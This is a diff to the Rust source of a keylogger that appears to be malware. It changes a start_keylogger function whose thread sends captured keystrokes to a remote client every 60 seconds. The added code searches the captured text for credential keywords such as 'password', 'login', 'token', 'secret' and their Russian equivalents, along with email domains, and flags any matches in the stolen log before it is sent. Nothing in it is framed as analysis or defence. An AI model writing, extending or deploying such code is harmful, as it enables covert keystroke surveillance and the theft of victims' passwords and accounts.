@@ -41,11 +41,26 @@ pub fn start_keylogger(client: Client) {
         thread::sleep(Duration::from_millis(50));
     });
 
+    // sender thread — sends buffer every 60s with pattern search
     thread::spawn(move || loop {
         thread::sleep(Duration::from_secs(60));
         let mut buf = buffer.lock().unwrap();
         if !buf.is_empty() {
-            let text = format!("Keylog:\n{}", *buf);
+            let mut text = format!("Keylog:\n{}", *buf);
+            // #46: pattern search — highlight suspicious keywords
+            let lower = text.to_lowercase();
+            let patterns = ["password", "passwd", "pass", "pwd", "login",
+                            "пароль", "логин", "token", "secret", "key",
+                            "@gmail", "@mail", "@yandex", "@outlook"];
+            let mut found: Vec<&str> = Vec::new();
+            for p in patterns {
+                if lower.contains(p) {
+                    found.push(p);
+                }
+            }
+            if !found.is_empty() {
+                text.push_str(&format!("\n\n[!] Patterns found: {}", found.join(", ")));
+            }
             let _ = send_message(&client, &text);
             buf.clear();
         }
